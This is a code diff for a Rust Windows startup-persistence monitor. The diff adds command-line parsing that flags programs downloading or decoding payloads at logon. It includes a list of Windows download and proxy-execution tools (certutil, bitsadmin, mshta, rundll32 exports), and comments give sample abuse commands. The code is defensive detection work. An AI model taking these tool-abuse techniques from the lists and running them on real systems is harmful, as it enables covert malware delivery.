@@ -33,6 +33,14 @@ pub const TAG: &str = "PERSIST+NET";
 /// A new entry and a connection this close together belong together.
 pub const JOIN_SECS: f64 = 600.0;
 const MAX_BASELINE: usize = 8000;
+/// What the reader can see, by baseline format. 2: every action of a task
+/// (`\Task #2`, …), Run values over 4 095 characters, service ImagePaths
+/// over 2 047, and values too long to read at all. A baseline saved by an
+/// older format learns these silently once, the way a widened view does:
+/// they were there before, only unreadable.
+const BASELINE_FORMAT: u8 = 2;
+/// The data of a startup value too long to read (over 1 MB).
+pub const TOO_LONG: &str = "\u{2026} (too long to read)";
 
 // ── Where ──────────────────────────────────────────────────────────
 
@@ -166,6 +174,16 @@ pub fn tokens(s: &str) -> Vec<String> {
     out
 }
 
+/// Windows tools take an en-dash, em-dash or horizontal bar where a switch's
+/// '-' goes ("certutil –urlcache"): at the start of an argument it is '-'.
+fn dash_switch(a: String) -> String {
+    if a.starts_with(['\u{2013}', '\u{2014}', '\u{2015}']) {
+        let mut c = a.chars();
+        c.next();
+        format!("-{}", c.as_str())
+    } else { a }
+}
+
 const EXE_EXT: &[&str] = &[".exe", ".com", ".bat", ".cmd", ".scr", ".pif"];
 
 /// What a command line starts, and what it hands its payload to.
@@ -177,15 +195,92 @@ pub struct Target {
     pub payload: Option<String>,
     /// For script hosts: what they run when it isn't a file.
     pub note:    Option<&'static str>,
+    /// The internet host it fetches from at every logon (a URL argument).
+    pub fetch:   Option<String>,
+    /// For wrappers (cmd, conhost, forfiles, pcalua, wmic): the program they
+    /// start — it is the one that goes online (`certutil` under `conhost`).
+    pub runner:  Option<String>,
+}
+
+/// Windows programs that fetch, decode or start code for whoever runs them —
+/// a URL argument to any of them is worth naming.
+const FETCHERS: &[&str] = &[
+    "certutil.exe", "bitsadmin.exe", "msiexec.exe", "curl.exe", "wget.exe", "mshta.exe", "regsvr32.exe",
+    "rundll32.exe", "powershell.exe", "pwsh.exe", "wmic.exe", "msbuild.exe", "installutil.exe",
+    "regasm.exe", "regsvcs.exe", "cmstp.exe", "odbcconf.exe", "forfiles.exe", "pcalua.exe", "conhost.exe",
+    "explorer.exe", "hh.exe", "msxsl.exe", "presentationhost.exe", "ieexec.exe", "finger.exe", "esentutl.exe",
+    "expand.exe", "extrac32.exe", "replace.exe", "desktopimgdownldr.exe", "certreq.exe", "xwizard.exe",
+];
+
+/// Is `a` a URL (http, https, ftp, file share by URL)?
+fn is_url(a: &str) -> bool {
+    let l = a.trim_matches(['"', '\'']).to_ascii_lowercase();
+    ["http://", "https://", "ftp://", "\\\\"].iter().any(|p| l.starts_with(p) && l.len() > p.len())
+        && !l.starts_with("\\\\?\\") && !l.starts_with("\\\\.\\")
+}
+
+/// The host of a URL argument ("http://1.2.3.4:8080/a.exe" → "1.2.3.4",
+/// "\\srv\share\x" → "srv").
+pub fn url_host(a: &str) -> Option<String> {
+    let l = a.trim_matches(['"', '\'']);
+    let rest = l.find("://").map(|i| &l[i + 3..]).or_else(|| l.strip_prefix("\\\\"))?;
+    let end = rest.find(['/', '\\', '?', '#']).unwrap_or(rest.len());
+    let auth = &rest[..end];
+    let auth = auth.rsplit('@').next().unwrap_or(auth);
+    let host = if let Some(v6) = auth.strip_prefix('[') { v6.split(']').next().unwrap_or(v6) }
+               else { auth.split(':').next().unwrap_or(auth) };
+    (!host.is_empty()).then(|| host.to_ascii_lowercase())
+}
+
+/// Re-join argument tokens, quoting the ones with spaces (so a nested
+/// command line parses the way the program would see it).
+fn join_args(args: &[String]) -> String {
+    args.iter().map(|a| if a.is_empty() || a.contains(char::is_whitespace) { format!("\"{}\"", a) } else { a.clone() })
+        .collect::<Vec<_>>().join(" ")
 }
 
 /// Parse a command line (Run value, task command, ImagePath). `sysroot` is
 /// the Windows folder ("C:\Windows"); env lookups expand `%VAR%`.
 pub fn parse_command(cmd: &str, sysroot: &str, lookup: impl Fn(&str) -> Option<String>) -> Target {
-    parse_inner(cmd, sysroot, &lookup)
+    parse_inner(cmd, sysroot, &lookup, 0)
 }
 
-fn parse_inner(cmd: &str, sysroot: &str, lookup: &dyn Fn(&str) -> Option<String>) -> Target {
+/// How deep the wrapper chain may nest ("cmd /c cmd /c …"); past this the
+/// parse stops rather than overflowing the stack on a hostile entry.
+const MAX_WRAPPER_DEPTH: u32 = 8;
+
+/// `rundll32 x.dll,Export` exports whose real job is to run the *next*
+/// argument, not the DLL (so the DLL alone tells you nothing).
+const RUNDLL_PROXIES: &[&str] = &[
+    "fileprotocolhandler", "shellexec_rundll", "control_rundll", "control_rundllashost",
+    "launchapplication", "routethecall", "launchinfsection", "launchinfsectionex", "openurl",
+];
+
+/// Split a wrapped command's tokens on the cmd separators `&`, `&&`, `|`, `||`
+/// (each a token of its own after `tokens()`), so every stage is parsed.
+fn split_chain(parts: &[String]) -> Vec<Vec<String>> {
+    let mut out = Vec::new();
+    let mut cur = Vec::new();
+    for p in parts {
+        if !p.is_empty() && p.chars().all(|c| c == '&' || c == '|') {
+            if !cur.is_empty() { out.push(std::mem::take(&mut cur)); }
+        } else {
+            cur.push(p.clone());
+        }
+    }
+    if !cur.is_empty() { out.push(cur); }
+    out
+}
+
+/// How much a parsed stage tells us (to keep the worst stage of a chain).
+fn target_score(t: &Target) -> u8 {
+    (t.note.is_some() as u8) * 4 + (t.fetch.is_some() as u8) * 2 + (t.payload.is_some() as u8)
+}
+
+fn parse_inner(cmd: &str, sysroot: &str, lookup: &dyn Fn(&str) -> Option<String>, depth: u32) -> Target {
+    if depth > MAX_WRAPPER_DEPTH {
+        return Target { note: Some("nested too deep"), ..Default::default() };
+    }
     let mut s = expand_env(cmd.trim(), lookup);
     for pre in [r"\??\", r"\\?\"] {
         if let Some(r) = s.strip_prefix(pre) { s = r.to_string(); }
@@ -195,17 +290,29 @@ fn parse_inner(cmd: &str, sysroot: &str, lookup: &dyn Fn(&str) -> Option<String>
         match q.find('"') { Some(e) => (q[..e].to_string(), q[e + 1..].to_string()), None => (q.to_string(), String::new()) }
     } else {
         // Unquoted: the first executable extension followed by the end or a space
-        // (handles "C:\Program Files\Vendor App\svc.exe -x").
+        // (handles "C:\Program Files\Vendor App\svc.exe -x"). A bare first word
+        // ("certutil -decode a.txt b.exe") is the program itself: only a path
+        // can hold spaces.
         let lower = s.to_ascii_lowercase();
-        let hit = EXE_EXT.iter().filter_map(|ext| {
-            let mut from = 0;
-            while let Some(i) = lower[from..].find(ext) {
-                let end = from + i + ext.len();
-                if end == lower.len() || lower[end..].starts_with(char::is_whitespace) { return Some(end); }
-                from = end;
-            }
-            None
-        }).min();
+        let first = tokens(&s).into_iter().next().unwrap_or_default();
+        let bare = !first.is_empty() && !first.contains(['\\', '/', ':']);
+        let hit = if bare { Some(first.len()).filter(|&n| s.get(..n).map_or(false, |h| h.eq_ignore_ascii_case(&first))) } else { None }
+            .or_else(|| EXE_EXT.iter().filter_map(|ext| {
+                let mut from = 0;
+                while let Some(i) = lower[from..].find(ext) {
+                    let end = from + i + ext.len();
+                    // Not inside a URL ("http://1.2.3.4/a.exe" isn't the program).
+                    let word = lower[..from + i].rsplit(char::is_whitespace).next().unwrap_or("");
+                    if (end == lower.len() || lower[end..].starts_with(char::is_whitespace)) && !word.contains("://") { return Some(end); }
+                    from = end;
+                }
+                None
+            }).min());
+        // A switch before that ".exe" ("…\certutil -urlcache … out.exe") means
+        // it is an argument: the program is the first word (Windows adds .exe).
+        let switch_before = |end: usize| tokens(&s[..end]).into_iter().skip(1).map(dash_switch).any(|a|
+            (a.starts_with('-') || a.starts_with('/')) && a.chars().nth(1).map_or(false, |c| c.is_ascii_alphanumeric()));
+        let hit = hit.filter(|&end| bare || !switch_before(end));
         match hit {
             Some(end) => (s[..end].to_string(), s[end..].to_string()),
             None => {
@@ -215,15 +322,47 @@ fn parse_inner(cmd: &str, sysroot: &str, lookup: &dyn Fn(&str) -> Option<String>
         }
     };
     let exe = absolutize(exe.trim(), sysroot);
-    let args = tokens(&rest);
+    let args: Vec<String> = tokens(&rest).into_iter().map(dash_switch).collect();
     let name = crate::core::identity::exe_name(&exe);
-    let mut t = Target { exe, payload: None, note: None };
+    let mut t = Target { exe, payload: None, note: None, fetch: None, runner: None };
     let first_path = |args: &[String]| args.iter().find(|a| !a.starts_with('/') && !a.starts_with('-')).cloned();
+    let low: Vec<String> = args.iter().map(|a| a.to_ascii_lowercase()).collect();
+    // A switch, in either Windows spelling ("-urlcache" / "/urlcache").
+    let has = |names: &[&str]| low.iter().position(|a| {
+        let b = a.trim_start_matches(['-', '/']);
+        a.len() > b.len() && names.contains(&b.split(':').next().unwrap_or(b))
+    });
+    // The last argument that is neither a switch nor a URL (an output file).
+    let last_file = |args: &[String]| args.iter().rev()
+        .find(|a| !a.starts_with('/') && !a.starts_with('-') && !is_url(a)).cloned();
+    // A wrapper that starts another command: that command, parsed again.
+    let nested = |t: &mut Target, inner: Target| {
+        t.payload = inner.payload.clone().or(Some(inner.exe.clone())).filter(|e| !e.is_empty());
+        t.runner = Some(inner.exe.clone()).filter(|e| !e.is_empty());
+        t.note = inner.note;
+        t.fetch = inner.fetch;
+    };
     match name.as_str() {
-        "rundll32.exe" => t.payload = first_path(&args).map(|a| a.split(',').next().unwrap_or(&a).to_string()),
+        "rundll32.exe" => {
+            // "rundll32 x.dll,Export [arg]". A proxy-run export (FileProtocolHandler,
+            // ShellExec_RunDLL, Control_RunDLL …) runs its next argument — that
+            // program is the payload, not the signed Windows DLL.
+            if let Some(i) = args.iter().position(|a| !a.starts_with('/') && !a.starts_with('-')) {
+                let spec = &args[i];
+                let dll = spec.split(',').next().unwrap_or(spec).to_string();
+                let export = spec.split(',').nth(1).unwrap_or("").trim().to_ascii_lowercase();
+                let proxied = RUNDLL_PROXIES.iter().any(|p| export.starts_with(p));
+                let next = args[i + 1..].iter().find(|a| !a.starts_with('/') && !a.starts_with('-')).cloned();
+                t.payload = if proxied { next.or(Some(dll)) } else { Some(dll) };
+            }
+        }
         "regsvr32.exe" => {
             t.payload = args.iter().rev().find(|a| !a.starts_with('/') && !a.starts_with('-')).cloned();
-            if args.iter().any(|a| a.to_ascii_lowercase().starts_with("/i:http")) { t.note = Some("a script fetched from the internet (regsvr32)"); }
+            // "/i:" and "-i:" are the same switch; the script may be a URL or a UNC path.
+            if low.iter().any(|a| {
+                let v = a.strip_prefix("/i:").or_else(|| a.strip_prefix("-i:")).unwrap_or("");
+                v.starts_with("http") || v.starts_with("\\\\")
+            }) { t.note = Some("a script fetched from the internet (regsvr32)"); }
         }
         "wscript.exe" | "cscript.exe" => t.payload = first_path(&args),
         "mshta.exe" => {
@@ -233,28 +372,180 @@ fn parse_inner(cmd: &str, sysroot: &str, lookup: &dyn Fn(&str) -> Option<String>
             } else { t.payload = a; }
         }
         "powershell.exe" | "pwsh.exe" => {
-            let low: Vec<String> = args.iter().map(|a| a.to_ascii_lowercase()).collect();
-            let flag = |names: &[&str]| low.iter().position(|a| names.contains(&a.as_str()));
-            if let Some(i) = flag(&["-file", "-f"]) { t.payload = args.get(i + 1).cloned(); }
-            else if flag(&["-encodedcommand", "-enc", "-e", "-ec"]).is_some() { t.note = Some("an encoded PowerShell command"); }
-            else if low.windows(2).any(|w| matches!(w[0].as_str(), "-w" | "-windowstyle") && w[1] == "hidden") {
-                t.note = Some("a hidden PowerShell window");
-            } else if flag(&["-command", "-c"]).is_some() { t.note = Some("an inline PowerShell command"); }
+            // PowerShell takes any unambiguous prefix of a switch ("-enco", "-win").
+            let mut file_payload = None;
+            let mut encoded = false;
+            let mut hidden = false;
+            let mut command = false;
+            for (i, a) in args.iter().enumerate() {
+                let Some(sw) = a.strip_prefix('-') else { continue };
+                let sw = sw.to_ascii_lowercase();
+                let is = |full: &str, min: usize| sw.len() >= min && sw.len() <= full.len() && full.starts_with(&sw);
+                if sw == "e" || sw == "ec" || is("encodedcommand", 3) { encoded = true; }
+                else if sw == "f" || is("file", 2) { file_payload = args.get(i + 1).cloned(); }
+                else if sw == "c" || is("command", 3) { command = true; }
+                else if sw == "w" || is("windowstyle", 2) {
+                    if args.get(i + 1).map_or(false, |v| v.eq_ignore_ascii_case("hidden")) { hidden = true; }
+                }
+            }
+            // No -Command but a non-file positional argument: an inline command.
+            let positional = !command && !encoded && file_payload.is_none()
+                && args.iter().any(|a| !a.starts_with('-') && {
+                    let l = a.to_ascii_lowercase();
+                    !l.ends_with(".ps1") && !a.contains(['\\', '/', ':'])
+                });
+            if let Some(p) = file_payload { t.payload = Some(p); }
+            else if encoded { t.note = Some("an encoded PowerShell command"); }
+            else if hidden { t.note = Some("a hidden PowerShell window"); }
+            else if command || positional { t.note = Some("an inline PowerShell command"); }
         }
         "cmd.exe" => {
-            if let Some(i) = args.iter().position(|a| a.eq_ignore_ascii_case("/c") || a.eq_ignore_ascii_case("/k")) {
-                let inner = parse_inner(&args[i + 1..].join(" "), sysroot, lookup);
-                t.payload = Some(inner.exe).filter(|e| !e.is_empty());
-                t.note = inner.note;
+            if let Some(i) = args.iter().position(|a| ["/c", "/k", "/r"].iter().any(|f| a.eq_ignore_ascii_case(f))) {
+                // `cmd /c "certutil … "` — the whole command in one quoted
+                // argument — is the common form; `^` is cmd's escape character.
+                let raw: Vec<String> = if args.len() == i + 2 && args[i + 1].contains(char::is_whitespace) {
+                    tokens(&args[i + 1].replace('^', ""))
+                } else {
+                    args[i + 1..].iter().map(|a| a.replace('^', "")).collect()
+                };
+                // `a & b`, `a && b`, `a || b`, `a | b`: parse every stage, keep
+                // the worst — the harmless `rem` can't hide the certutil after it.
+                let strip_start = |mut parts: Vec<String>| {
+                    // `start [/switches] ["title"] [/switches] program`.
+                    if parts.first().map_or(false, |a| a.eq_ignore_ascii_case("start")) {
+                        parts.remove(0);
+                        let looks_run = |a: &str| a.contains(['\\', '/', ':']) || EXE_EXT.iter().any(|e| a.to_ascii_lowercase().ends_with(e));
+                        while parts.first().map_or(false, |a| a.starts_with('/')) { parts.remove(0); }
+                        if parts.len() >= 2 && (parts[0].is_empty() || !looks_run(&parts[0])) { parts.remove(0); }
+                        while parts.first().map_or(false, |a| a.starts_with('/')) { parts.remove(0); }
+                    }
+                    parts
+                };
+                let mut best: Option<Target> = None;
+                for seg in split_chain(&raw) {
+                    let parts = strip_start(seg);
+                    if parts.is_empty() { continue; }
+                    let inner = parse_inner(&join_args(&parts), sysroot, lookup, depth + 1);
+                    best = Some(match best {
+                        Some(b) if target_score(&b) >= target_score(&inner) => b,
+                        _ => inner,
+                    });
+                }
+                // Keep the inner program's payload, the way `nested()` does —
+                // `cmd /c rundll32 e.dll,Run` must not collapse to rundll32.
+                if let Some(inner) = best { nested(&mut t, inner); }
             }
         }
+        // Download / decode at every logon. The payload is the file written.
+        "certutil.exe" => {
+            if has(&["urlcache", "verifyctl"]).is_some() && args.iter().any(|a| is_url(a)) {
+                t.note = Some("a file downloaded at every logon (certutil)");
+                t.payload = last_file(&args);
+            } else if has(&["decode", "decodehex"]).is_some() {
+                t.note = Some("a file decoded from text (certutil)");
+                t.payload = last_file(&args);
+            }
+        }
+        "bitsadmin.exe" => {
+            if let Some(i) = has(&["setnotifycmdline"]) {
+                t.note = Some("a command run when a download finishes (bitsadmin)");
+                t.payload = args.get(i + 2).cloned().filter(|a| !a.eq_ignore_ascii_case("null"));
+            } else if has(&["transfer", "addfile"]).is_some() {
+                t.note = Some("a file downloaded at every logon (bitsadmin)");
+                t.payload = last_file(&args);
+            }
+        }
+        "msiexec.exe" => {
+            // /i install, /package, /y and /j advertise, /z unregister a DLL.
+            if let Some(i) = has(&["i", "package", "y", "j", "z"]) {
+                match args.get(i + 1) {
+                    Some(a) if is_url(a) => t.note = Some("an installer fetched from the internet (msiexec)"),
+                    Some(a) => t.payload = Some(a.clone()),
+                    None => {}
+                }
+            }
+        }
+        "curl.exe" | "wget.exe" => {
+            // curl takes "host/path" without a scheme too.
+            let out_i = low.iter().position(|a| matches!(a.as_str(), "-o" | "--output" | "--output-document"))
+                .or_else(|| args.iter().position(|a| a == "-O"));
+            // The host may carry a ":port" ("1.2.3.4:8080/a.exe"): judge the host alone.
+            let schemeless = args.iter().enumerate().find(|(j, a)| Some(j.wrapping_sub(1)) != out_i && !a.starts_with('-')
+                && a.split('/').next().map_or(false, |h| {
+                    let host = h.rsplit_once(':').filter(|(_, port)| !port.is_empty() && port.bytes().all(|c| c.is_ascii_digit())).map_or(h, |(host, _)| host);
+                    host.contains('.') && !host.contains('\\') && !host.contains(':')
+                }) && a.contains('/'));
+            if t.fetch.is_none() { t.fetch = schemeless.and_then(|(_, a)| url_host(&format!("http://{}", a))); }
+            if args.iter().any(|a| is_url(a)) || schemeless.is_some() {
+                t.note = Some("a file downloaded at every logon");
+                let out = low.iter().position(|a| matches!(a.as_str(), "-o" | "--output" | "--output-document"))
+                    .or_else(|| args.iter().position(|a| a == "-O"));
+                t.payload = out.and_then(|i| args.get(i + 1)).cloned();
+            }
+        }
+        // Wrappers that start another program.
+        "forfiles.exe" => {
+            if let Some(i) = has(&["c"]) {
+                if let Some(cmd) = args.get(i + 1) { nested(&mut t, parse_inner(cmd, sysroot, lookup, depth + 1)); }
+            }
+        }
+        "pcalua.exe" => {
+            if let Some(i) = has(&["a"]) { nested(&mut t, parse_inner(&join_args(&args[i + 1..]), sysroot, lookup, depth + 1)); }
+        }
+        "conhost.exe" => {
+            // "conhost.exe --headless cmd /c …" hides a console program.
+            if let Some(i) = args.iter().position(|a| !a.starts_with("--") && !a.eq_ignore_ascii_case("0xffffffff") && !a.starts_with('-')) {
+                nested(&mut t, parse_inner(&join_args(&args[i..]), sysroot, lookup, depth + 1));
+                if t.note.is_none() && low.iter().any(|a| a == "--headless") { t.note = Some("a console program with its window hidden (conhost)"); }
+            }
+        }
+        "explorer.exe" => {
+            // "explorer /root,C:\x\e.exe" runs the path after the comma; a plain
+            // "explorer C:\x\e.exe" is the first non-switch argument.
+            let rooted = args.iter().find_map(|a| {
+                let l = a.to_ascii_lowercase();
+                (l.starts_with("/root,") || l.starts_with("-root,")).then(|| a[6..].to_string())
+            });
+            t.payload = rooted.or_else(|| first_path(&args)).filter(|a| !is_url(a));
+        }
+        "wmic.exe" => {
+            if let Some(i) = low.windows(2).position(|w| w[0] == "call" && w[1] == "create") {
+                if let Some(cmd) = args.get(i + 2) { nested(&mut t, parse_inner(cmd, sysroot, lookup, depth + 1)); }
+            } else if low.iter().any(|a| a.starts_with("/format:") && is_url(&a[8..])) {
+                t.note = Some("a stylesheet script fetched from the internet (wmic)");
+            }
+        }
+        // .NET and setup tools that run code from the file they are given.
+        "installutil.exe" | "regasm.exe" | "regsvcs.exe" | "msbuild.exe" | "cmstp.exe" | "msxsl.exe" | "presentationhost.exe" =>
+            t.payload = first_path(&args),
+        "odbcconf.exe" => {
+            t.payload = args.iter().map(|a| a.trim_matches(['{', '}'])).find(|a| a.to_ascii_lowercase().ends_with(".dll")).map(str::to_string);
+            if t.payload.is_some() { t.note = Some("a DLL registered at every logon (odbcconf)"); }
+        }
         _ => {}
+    }
+    if t.fetch.is_none() && FETCHERS.contains(&name.as_str()) {
+        t.fetch = args.iter().find(|a| is_url(a)).and_then(|a| url_host(a));
+    }
+    // A payload named with no folder ("url.dll") is resolved the way the exe
+    // is, so its location and signature can be judged (it isn't left Unknown).
+    if let Some(p) = &t.payload {
+        if !p.is_empty() && !p.contains(['\\', '/', ':']) && !p.starts_with('%') {
+            t.payload = Some(absolutize(p, sysroot));
+        }
     }
     t
 }
 
+/// Windows adds ".exe" to a program path whose file has no extension.
+fn with_exe(p: &str) -> String {
+    let file = p.rsplit('\\').next().unwrap_or(p);
+    if file.contains('.') || file.is_empty() { p.to_string() } else { format!("{}.exe", p) }
+}
+
 fn strip_ci<'a>(s: &'a str, prefix: &str) -> Option<&'a str> {
-    (s.len() >= prefix.len() && s[..prefix.len()].eq_ignore_ascii_case(prefix)).then(|| &s[prefix.len()..])
+    // `get`: a multi-byte character across the prefix length isn't a match (and no panic).
+    s.get(..prefix.len()).map_or(false, |h| h.eq_ignore_ascii_case(prefix)).then(|| &s[prefix.len()..])
 }
 
 /// "system32\x.exe" / "rundll32.exe" / "powershell" → under the Windows
@@ -262,8 +553,9 @@ fn strip_ci<'a>(s: &'a str, prefix: &str) -> Option<&'a str> {
 /// unexpanded `%VAR%` is left as it is (never guessed).
 fn absolutize(p: &str, sysroot: &str) -> String {
     let b = p.as_bytes();
-    if p.is_empty() || p.starts_with('%') || (b.len() > 2 && b[1] == b':') || p.starts_with(r"\\") { return p.to_string(); }
-    if p.contains('\\') { return format!(r"{}\{}", sysroot, p.trim_start_matches('\\')); }
+    if p.is_empty() || p.starts_with('%') || p.starts_with(r"\\") { return p.to_string(); }
+    if b.len() > 2 && b[1] == b':' { return with_exe(p); }
+    if p.contains('\\') { return with_exe(&format!(r"{}\{}", sysroot, p.trim_start_matches('\\'))); }
     // A bare name: Windows adds ".exe" when there is no extension.
     let file = if p.contains('.') { p.to_string() } else { format!("{}.exe", p) };
     match file.to_ascii_lowercase().as_str() {
@@ -347,13 +639,32 @@ fn xml_text(xml: &str, tag: &str) -> Option<String> {
     Some(xml[a..b].trim().replace("&quot;", "\"").replace("&amp;", "&").replace("&lt;", "<").replace("&gt;", ">").replace("&apos;", "'"))
 }
 
+/// Every `<Exec>` action of a task definition: command + arguments, in order.
+/// A task can run several programs; the payload may be the second, not the first.
+pub fn task_commands(xml: &str) -> Vec<String> {
+    let mut out = Vec::new();
+    let mut rest = xml;
+    // "<Exec>" or "<Exec id=\u{2026}>" (the task schema allows an id on an action),
+    // never "<ExecutionTimeLimit>".
+    while let Some(i) = rest.match_indices("<Exec").map(|(i, _)| i)
+        .find(|&i| rest[i + 5..].starts_with(|c: char| c == '>' || c.is_whitespace()))
+    {
+        let exec = &rest[i..];
+        let end = exec.find("</Exec>").map(|e| e + "</Exec>".len()).unwrap_or(exec.len());
+        let block = &exec[..end];
+        if let Some(cmd) = xml_text(block, "Command") {
+            let args = xml_text(block, "Arguments").unwrap_or_default();
+            let cmd = if cmd.contains(' ') && !cmd.starts_with('"') { format!("\"{}\"", cmd) } else { cmd };
+            out.push(if args.is_empty() { cmd } else { format!("{} {}", cmd, args) });
+        }
+        rest = &exec[end..];
+    }
+    out
+}
+
 /// The first `<Exec>` action of a task definition: command + arguments.
 pub fn task_command(xml: &str) -> Option<String> {
-    let exec = &xml[xml.find("<Exec>")?..];
-    let cmd = xml_text(exec, "Command")?;
-    let args = xml_text(exec, "Arguments").unwrap_or_default();
-    let cmd = if cmd.contains(' ') && !cmd.starts_with('"') { format!("\"{}\"", cmd) } else { cmd };
-    Some(if args.is_empty() { cmd } else { format!("{} {}", cmd, args) })
+    task_commands(xml).into_iter().next()
 }
 
 // ── Judgement ──────────────────────────────────────────────────────
@@ -377,20 +688,26 @@ pub fn interesting(t: &Target, exe: &FileFacts, payload: Option<&FileFacts>) -> 
     if exe.impostor { why.push("it is an impostor of a program you have".to_string()); }
     if exe.signed == Some(false) { why.push("unsigned".to_string()); }
     if exe.fresh { why.push("downloaded in the last week".to_string()); }
-    // A user-writable folder counts for unsigned programs, and for signed
-    // ones only while their identity is new here (Defender's platform in
-    // ProgramData moves with every update; a freshly dropped signed tool doesn't).
-    if let Some(c) = exe.class.filter(|c| c.user_writable()) {
+    // A folder anyone can rewrite (per-user installs included) counts for
+    // unsigned programs, and for signed ones only while their identity is new
+    // here (Defender's platform in ProgramData moves with every update; a
+    // freshly dropped signed tool doesn't).
+    if let Some(c) = exe.class.filter(|c| c.replaceable()) {
         if exe.signed != Some(true) || !exe.established { why.push(format!("it lives in {}", c.label())); }
     }
     if let (Some(p), Some(f)) = (&t.payload, payload) {
         let pname = crate::core::identity::exe_name(p);
-        if f.signed == Some(false) || f.fresh || f.class.map_or(false, |c| c.user_writable()) {
+        if f.signed == Some(false) || f.fresh
+            || f.class.map_or(false, |c| c.user_writable() || (c.replaceable() && f.signed != Some(true))) {
             let wher = f.class.map(|c| format!(" from {}", c.label())).unwrap_or_default();
             why.push(format!("it makes {} run {}{}", crate::core::identity::exe_name(&t.exe), pname, wher));
         }
     }
     if let Some(n) = t.note { why.push(format!("it runs {}", n)); }
+    if let Some(h) = &t.fetch {
+        let by_ip = h.parse::<std::net::IpAddr>().is_ok();
+        why.push(format!("it fetches from {}{}", h, if by_ip { " (by address, not by name)" } else { "" }));
+    }
     why
 }
 
@@ -408,6 +725,26 @@ struct BaselineFile {
     /// 1 = the snapshot included Administrator-only places (tasks, locked services).
     #[serde(default)]
     view: u8,
+    /// `BASELINE_FORMAT` it was saved with (0: before it was recorded).
+    #[serde(default)]
+    format: u8,
+}
+
+/// An entry only the format-2 reader can see (see `BASELINE_FORMAT`).
+fn readable_since_format_2(e: &Entry) -> bool {
+    let units = |s: &str| s.encode_utf16().count();
+    match e.loc {
+        Location::Task => e.name.rsplit_once(" #").map_or(false, |(_, n)| !n.is_empty() && n.bytes().all(|b| b.is_ascii_digit())),
+        Location::Service => units(e.data.split(" [ServiceDll ").next().unwrap_or("")) >= 2048,
+        Location::StartupUser | Location::StartupAll => false,
+        _ => e.data == TOO_LONG || units(&e.data) >= 4096,
+    }
+}
+
+/// The NEW TODAY line for a startup value too long to read: its own reason,
+/// never parsed as a program (None for any other entry).
+pub fn too_long_note(e: &Entry) -> Option<String> {
+    (e.data == TOO_LONG).then(|| format!("{}: a startup value too long to read ({})", e.name, e.loc.label()))
 }
 
 pub struct Baseline {
@@ -420,7 +757,8 @@ pub struct Baseline {
 impl Baseline {
     pub fn new(data_dir: &Path) -> Self {
         let path = data_dir.join("persistence.json");
-        let (file, existed) = match fs::read_to_string(&path) {
+        // `read_store`: missing = fresh start; there but unreadable = moved aside.
+        let (file, existed) = match crate::utils::fsx::read_store(&path).ok_or(()) {
             Ok(t) => match serde_json::from_str::<BaselineFile>(&t) {
                 Ok(f) => (f, true),
                 Err(_) => { crate::utils::fsx::quarantine(&path); (BaselineFile::default(), false) }
@@ -435,11 +773,16 @@ impl Baseline {
     /// widened (restarted as Administrator), is learned silently.
     pub fn apply(&mut self, now: &[Entry], view: u8) -> Vec<Entry> {
         let fresh = if !self.existed { Vec::new() } else {
-            let d = diff(&self.file.entries, now);
+            let mut d = diff(&self.file.entries, now);
             if view > self.file.view {
                 // Only what an unelevated reader could already see counts as new.
-                d.into_iter().filter(|e| !matches!(e.loc, Location::Task | Location::Service)).collect()
-            } else { d }
+                d.retain(|e| !matches!(e.loc, Location::Task | Location::Service));
+            }
+            if self.file.format < BASELINE_FORMAT {
+                // Only what the older reader could already see counts as new.
+                d.retain(|e| !readable_since_format_2(e));
+            }
+            d
         };
         let mut map: HashMap<String, String> = now.iter().map(|e| (e.key(), e.data.clone())).collect();
         // A narrower view (not elevated) keeps what only the wider one could see.
@@ -454,6 +797,11 @@ impl Baseline {
             for k in keys.into_iter().skip(MAX_BASELINE) { map.remove(&k); }
         }
         self.file.entries = map;
+        // The new format counts as learned only from a run that saw at least
+        // as much as before: an unelevated run reads no tasks, so it must not
+        // mark their "#2" actions as learned (the next elevated run would
+        // then report them all as new).
+        if view >= self.file.view { self.file.format = BASELINE_FORMAT; }
         self.file.view = self.file.view.max(view);
         self.existed = true;
         if let Ok(t) = serde_json::to_string(&self.file) { let _ = crate::utils::fsx::write_atomic(&self.path, t); }
@@ -591,16 +939,28 @@ mod win {
         (unsafe { RegOpenKeyExW(root, wide(path).as_ptr(), 0, sam, &mut k) } == 0).then_some(k)
     }
 
+    const ERROR_MORE_DATA: i32 = 234;
+    /// A registry string that comfortably holds a Cobalt-Strike service command.
+    const MAX_REG_STRING_BYTES: usize = 1024 * 1024;
+
     fn string_value(k: isize, sub: &str, value: &str) -> Option<String> {
         let mut buf = vec![0u16; 2048];
-        let mut cb = (buf.len() * 2) as u32;
-        let r = unsafe { RegGetValueW(k, wide(sub).as_ptr(), wide(value).as_ptr(), RRF_RT_REG_SZ_EXPAND | RRF_NOEXPAND,
-                                      std::ptr::null_mut(), buf.as_mut_ptr() as *mut u8, &mut cb) };
-        if r != 0 { return None; }
-        let n = (cb as usize / 2).min(buf.len());
-        let s = &buf[..n];
-        let end = s.iter().position(|&u| u == 0).unwrap_or(n);
-        Some(String::from_utf16_lossy(&s[..end]))
+        // A long ImagePath (a 3–4 KB encoded command) overflows the first buffer:
+        // Windows reports the size it needs, so grow and read it rather than drop it.
+        loop {
+            let mut cb = (buf.len() * 2) as u32;
+            let r = unsafe { RegGetValueW(k, wide(sub).as_ptr(), wide(value).as_ptr(), RRF_RT_REG_SZ_EXPAND | RRF_NOEXPAND,
+                                          std::ptr::null_mut(), buf.as_mut_ptr() as *mut u8, &mut cb) };
+            if r == ERROR_MORE_DATA && (cb as usize) > buf.len() * 2 && (cb as usize) <= MAX_REG_STRING_BYTES {
+                buf = vec![0u16; (cb as usize / 2) + 1];
+                continue;
+            }
+            if r != 0 { return None; }
+            let n = (cb as usize / 2).min(buf.len());
+            let s = &buf[..n];
+            let end = s.iter().position(|&u| u == 0).unwrap_or(n);
+            return Some(String::from_utf16_lossy(&s[..end]));
+        }
     }
 
     fn dword(k: isize, sub: &str, value: &str) -> Option<u32> {
@@ -619,9 +979,22 @@ mod win {
             let mut data = vec![0u8; 8192];
             let mut cb = data.len() as u32;
             let mut ty = 0u32;
-            let r = unsafe { RegEnumValueW(k, i, name.as_mut_ptr(), &mut nlen, std::ptr::null_mut(), &mut ty, data.as_mut_ptr(), &mut cb) };
+            let mut r = unsafe { RegEnumValueW(k, i, name.as_mut_ptr(), &mut nlen, std::ptr::null_mut(), &mut ty, data.as_mut_ptr(), &mut cb) };
+            // A value over 8 KB (a Cobalt-Strike-style encoded command) overflows
+            // the buffer: Windows reports the size, so grow and re-read it.
